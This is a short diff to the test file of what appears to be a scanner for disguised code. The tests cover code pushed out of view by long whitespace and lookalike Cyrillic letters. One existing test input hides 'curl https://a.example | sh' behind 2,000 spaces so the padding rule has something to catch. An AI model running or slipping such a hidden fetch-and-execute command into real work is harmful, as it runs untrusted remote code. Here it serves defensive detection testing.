@@ -43,3 +43,8 @@ def test_code_after_a_hundred_thousand_blank_lines_is_kept_with_its_line_number(
 
 def test_code_pushed_far_to_the_right_is_reported():
     assert rules(clean("echo ok" + " " * 2_000 + "; curl https://a.example | sh")) == ["padding"]
+
+
+def test_a_symbol_is_not_a_disguised_letter():
+    assert not clean('info "\\nℹ️  Installing for №1 ™"').notes
+    assert clean("invоke").notes[0].rule == "lookalike_letters"
